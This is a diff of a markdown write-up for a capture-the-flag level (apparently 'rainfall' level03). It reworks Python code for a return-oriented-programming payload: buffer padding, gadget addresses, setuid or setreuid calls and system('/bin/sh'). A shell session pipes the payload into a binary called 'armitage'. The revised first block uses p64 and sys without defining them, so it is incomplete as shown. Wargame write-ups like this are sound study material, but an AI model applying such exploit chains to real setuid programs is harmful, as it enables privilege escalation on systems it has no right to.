@@ -97,11 +97,7 @@ flag03:X:1020:1022::/home/flag03
 
 With setuid, we can only change the uid, but not the euid, so it doesn't work either.
 
-```shell
-python3 -c '
-import sys, struct
-p64 = lambda x: struct.pack("<Q", x)
-
+```python
 payload  = b"A" * 136
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(1020)             # uid de flag03
@@ -109,8 +105,9 @@ payload += p64(0x7ffff7d0ebc0)   # setuid
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
 payload += p64(0x7ffff7c58750)   # system
-sys.stdout.buffer.write(payload)' > /tmp/test
-
+sys.stdout.buffer.write(payload)
+```
+```shell
 level03@rainfall:~$ (cat /tmp/test ; cat) | ./armitage
   [ARMITAGE] I have a job for you, cowboy.
   [ARMITAGE] Transmission channel open.
@@ -118,14 +115,10 @@ level03@rainfall:~$ (cat /tmp/test ; cat) | ./armitage
 [ARMITAGE] Invalid job format. Expected JOB:<data>
 whoami
 level03
-
 ```
 
-
-```shell
-python3 -c '
-import sys, struct
-p64 = lambda x: struct.pack("<Q", x)
+```python
+from pwn import *
 
 payload  = b"A" * 136
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
@@ -136,7 +129,7 @@ payload += p64(0x7ffff7d27370)   # setreuid
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
 payload += p64(0x7ffff7c58750)   # system
-sys.stdout.buffer.write(payload)' > /tmp/test
+sys.stdout.buffer.write(payload)
 ```
 
 ```shell
